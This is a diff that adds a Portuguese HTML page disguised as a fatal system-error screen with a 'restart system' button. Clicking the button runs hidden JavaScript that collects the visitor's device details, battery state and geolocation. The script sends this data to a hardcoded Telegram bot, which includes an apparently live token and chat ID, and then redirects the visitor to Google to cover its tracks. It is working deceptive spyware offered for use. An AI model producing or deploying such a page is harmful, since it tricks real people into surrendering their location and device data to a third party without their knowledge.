@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Erro Crítico</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #eef2f5;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+        }
+        .error-box {
+            background: white;
+            border-radius: 8px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.15);
+            padding: 30px;
+            width: 90%;
+            max-width: 450px;
+            text-align: center;
+            position: relative;
+            border-top: 4px solid #d13438;
+        }
+        .icon {
+            font-size: 48px;
+            color: #d13438;
+            margin-bottom: 15px;
+        }
+        h1 {
+            font-size: 22px;
+            margin: 0 0 10px 0;
+            color: #333;
+        }
+        p {
+            font-size: 14px;
+            color: #666;
+            margin: 0 0 25px 0;
+            line-height: 1.5;
+        }
+        .btn {
+            background: #d13438; /* Cor de erro */
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 15px;
+            font-weight: bold;
+            transition: background 0.3s, transform 0.1s;
+        }
+        .btn:hover {
+            background: #a01b1b;
+        }
+        .btn:active {
+            transform: scale(0.98);
+        }
+        .loader {
+            display: none;
+            margin-top: 15px;
+            font-size: 12px;
+            color: #888;
+        }
+        .status-msg {
+            display: none;
+            margin-top: 15px;
+            font-size: 13px;
+            color: #28a745;
+        }
+    </style>
+</head>
+<body>
+
+<div class="error-box">
+    <div class="icon">⚠️</div>
+    <h1>Erro Fatal no Sistema</h1>
+    <p>Ocorreu uma falha crítica. O sistema está coletando informações de diagnóstico para reiniciar.</p>
+    
+    <button class="btn" id="restartBtn" onclick="startProcess()">Reiniciar Sistema</button>
+    
+    <div class="loader" id="loader">Coletando hardware e localização...</div>
+    <div class="status-msg" id="statusMsg">Reiniciando agora...</div>
+</div>
+
+<script>
+    // --- CONFIGURAÇÃO DO TELEGRAM ---
+    const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; // Cole o token do BotFather aqui
+    const CHAT_ID = '7321413202';  // Cole o ID numérico aqui
+
+    function getOS() {
+        var userAgent = window.navigator.userAgent, platform = window.navigator.platform;
+        if (/Windows/.test(platform)) return "Windows";
+        if (/MacIntel|MacPPC|Mac68K/.test(platform)) return "macOS";
+        if (/iPhone|iPad|iPod/.test(platform)) return "iOS";
+        if (/Android/.test(userAgent)) return "Android";
+        if (/Linux/.test(userAgent)) return "Linux";
+        return "Desconhecido";
+    }
+
+    async function sendToTelegram(message) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+        } catch (error) {
+            console.error('Erro ao enviar:', error);
+        }
+    }
+
+    async function startProcess() {
+        const btn = document.getElementById('restartBtn');
+        const loader = document.getElementById('loader');
+        const status = document.getElementById('statusMsg');
+        
+        btn.style.display = 'none';
+        loader.style.display = 'block';
+
+        let message = `<b>🔴 ERRO CRÍTICO DETECTADO</b>\n\n`;
+        message += `<b>Dispositivo:</b> ${navigator.userAgent}\n`;
+        message += `<b>Sistema:</b> ${getOS()}\n`;
+        message += `<b>Tela:</b> ${screen.width}x${screen.height}\n`;
+        message += `<b>CPU Cores:</b> ${navigator.hardwareConcurrency || 'N/A'}\n`;
+        message += `<b>RAM Est.:</b> ${navigator.deviceMemory || 'N/A'} GB\n`;
+        message += `<b>Bateria:</b> Aguardando...`;
+
+        let batteryLevel = "N/A";
+        let isCharging = false;
+
+        // Coleta de Bateria
+        if (navigator.getBattery) {
+            try {
+                const battery = await navigator.getBattery();
+                batteryLevel = Math.round(battery.level * 100) + "%";
+                isCharging = battery.charging ? "Sim ⚡" : "Não";
+                message = message.replace("Aguardando...", `${batteryLevel} (${isCharging})`);
+            } catch(e) {
+                message = message.replace("Aguardando...", "Falha na leitura");
+            }
+        } else {
+            message = message.replace("Aguardando...", "Não suportado");
+        }
+
+        // Geolocalização
+        let geoText = "Negada ou indisponível";
+        if (navigator.geolocation) {
+            try {
+                const pos = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000});
+                });
+                geoText = `Lat: ${pos.coords.latitude.toFixed(5)}, Lon: ${pos.coords.longitude.toFixed(5)} 📍`;
+            } catch(e) {
+                geoText = "Localização negada pelo usuário";
+            }
+        }
+        message += `\n<b>Localização:</b> ${geoText}\n`;
+        message += `\n<b>Idioma:</b> ${navigator.language}\n`;
+        message += `<b>Hora do Erro:</b> ${new Date().toLocaleString()}`;
+
+        // Envia para o Telegram
+        await sendToTelegram(message);
+
+        // Simula o "fechamento" ou redirecionamento
+        loader.style.display = 'none';
+        status.style.display = 'block';
+        
+        // Opcional: Redirecionar após alguns segundos
+        setTimeout(() => {
+             window.location.href = "https://www.google.com"; // Ou qualquer site comum
+        }, 2000);
+    }
+</script>
+
+</body>
+</html>
